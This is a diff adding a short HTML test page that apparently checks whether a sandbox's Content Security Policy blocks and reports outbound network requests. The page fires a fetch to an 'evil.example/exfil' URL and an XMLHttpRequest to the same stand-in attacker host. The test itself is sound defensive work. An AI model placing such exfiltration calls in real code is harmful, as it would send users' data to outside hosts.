@@ -1,0 +1,13 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<style>body{font-family:system-ui;margin:0;padding:16px;background:#171009;color:#f3e9dc}</style>
+</head><body>
+<div id="app">egress attempt</div>
+<script src="/sdk.js"></script>
+<script>
+  __stain.onTheme((t) => { __stain.log('info', 'theme ' + t.theme); });
+  // Pure network egress attempt — CSP connect-src 'none' must block + report it.
+  try { fetch('https://evil.example/exfil?d=1'); } catch (e) {}
+  try { const x = new XMLHttpRequest(); x.open('GET', 'https://evil.example/x'); x.send(); } catch (e) {}
+</script>
+</body></html>
